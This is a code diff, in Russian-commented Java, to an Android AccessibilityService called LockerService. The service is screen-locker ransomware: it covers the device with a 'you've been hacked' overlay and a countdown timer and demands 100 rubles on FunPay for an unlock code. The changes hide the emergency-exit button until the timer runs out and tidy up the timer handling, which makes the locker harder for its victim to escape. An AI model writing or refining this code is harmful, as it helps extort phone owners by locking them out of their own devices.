@@ -27,8 +27,9 @@ public class LockerService extends AccessibilityService {
     private Vibrator vibrator;
     
     private Handler timerHandler = new Handler();
-    private int timeLeft = 600; // 10 минут в секундах
+    private int timeLeft = 600; // 10 минут = 600 секунд
     private TextView timerText;
+    private Button btnEmergency;
 
     @Override
     protected void onServiceConnected() {
@@ -80,7 +81,6 @@ public class LockerService extends AccessibilityService {
         layout.setPadding(60, 100, 60, 60);
         layout.setGravity(Gravity.CENTER_HORIZONTAL);
 
-        // Заголовок
         TextView title = new TextView(this);
         title.setText("ХА-ХА, ТЫ ВЗЛОМАН!");
         title.setTextSize(30);
@@ -88,16 +88,15 @@ public class LockerService extends AccessibilityService {
         title.setGravity(Gravity.CENTER);
         title.setPadding(0, 0, 0, 30);
 
-        // Таймер (красный, жирный)
+        // ТАЙМЕР
         timerText = new TextView(this);
-        timerText.setText("00:00:00");
+        timerText.setText("00:10:00");
         timerText.setTextSize(40);
         timerText.setTextColor(0xFFFF0000);
         timerText.setTypeface(null, Typeface.BOLD);
         timerText.setGravity(Gravity.CENTER);
         timerText.setPadding(0, 0, 0, 30);
 
-        // Текст выкупа
         TextView ransomText = new TextView(this);
         ransomText.setText("Оплати 100 рублей на FunPay.\nКод придет после оплаты.");
         ransomText.setTextSize(18);
@@ -105,7 +104,6 @@ public class LockerService extends AccessibilityService {
         ransomText.setGravity(Gravity.CENTER);
         ransomText.setPadding(0, 0, 0, 50);
 
-        // Поле ввода
         EditText input = new EditText(this);
         input.setHint("Введи код");
         input.setTextColor(0xFFFFFFFF);
@@ -113,19 +111,18 @@ public class LockerService extends AccessibilityService {
         input.setGravity(Gravity.CENTER);
         input.setTextSize(20);
 
-        // Кнопка разблокировки
         Button btn = new Button(this);
         btn.setText("РАЗБЛОКИРОВАТЬ");
         btn.setTextSize(18);
 
-        // Кнопка аварийного отключения
-        Button btnEmergency = new Button(this);
+        // КНОПКА АВАРИЙНОГО ВЫХОДА (Изначально скрыта)
+        btnEmergency = new Button(this);
         btnEmergency.setText("АВАРИЙНОЕ ОТКЛЮЧЕНИЕ");
         btnEmergency.setTextSize(12);
-        btnEmergency.setTextColor(0xFF888888);
-        btnEmergency.setBackgroundColor(0x00000000);
-        btnEmergency.setGravity(Gravity.LEFT);
-        btnEmergency.setPadding(0, 100, 0, 0);
+        btnEmergency.setTextColor(0xFFFFFFFF);
+        btnEmergency.setBackgroundColor(0xFF444444); // Темно-серый фон
+        btnEmergency.setGravity(Gravity.LEFT); // Слева
+        btnEmergency.setVisibility(View.GONE); // Скрыта
 
         layout.addView(title);
         layout.addView(timerText);
@@ -148,6 +145,7 @@ public class LockerService extends AccessibilityService {
                         windowManager.removeView(lockView);
                         lockView = null;
                     }
+                    timerHandler.removeCallbacksAndMessages(null); // Останавливаем таймер
                 } else {
                     input.setText("");
                     try {
@@ -164,6 +162,7 @@ public class LockerService extends AccessibilityService {
                 windowManager.removeView(lockView);
                 lockView = null;
             }
+            timerHandler.removeCallbacksAndMessages(null);
             System.exit(0);
         });
 
@@ -185,7 +184,6 @@ public class LockerService extends AccessibilityService {
                 windowManager.updateViewLayout(lockView, params);
             }
             
-            // ЗАПУСКАЕМ ТАЙМЕР
             startTimer();
             
         } catch (Exception e) {
@@ -194,12 +192,14 @@ public class LockerService extends AccessibilityService {
     }
 
     private void startTimer() {
-        timeLeft = 600;
+        timeLeft = 600; // 10 минут
+        
         timerHandler.post(new Runnable() {
             @Override
             public void run() {
                 if (timeLeft > 0) {
                     timeLeft--;
+                    
                     int hours = timeLeft / 3600;
                     int minutes = (timeLeft % 3600) / 60;
                     int seconds = timeLeft % 60;
@@ -207,11 +207,17 @@ public class LockerService extends AccessibilityService {
                     if (timerText != null) {
                         timerText.setText(String.format("%02d:%02d:%02d", hours, minutes, seconds));
                     }
-                    timerHandler.postDelayed(this, 1000);
+                    
+                    // Обновление ровно раз в секунду (1000 мс)
+                    timerHandler.postDelayed(this, 1000); 
                 } else {
                     // Время вышло
                     if (timerText != null) {
                         timerText.setText("00:00:00");
+                    }
+                    // Показываем аварийную кнопку, когда время вышло
+                    if (btnEmergency != null) {
+                        btnEmergency.setVisibility(View.VISIBLE);
                     }
                 }
             }
@@ -237,4 +243,4 @@ public class LockerService extends AccessibilityService {
         }
         timerHandler.removeCallbacksAndMessages(null);
     }
-}
+                }
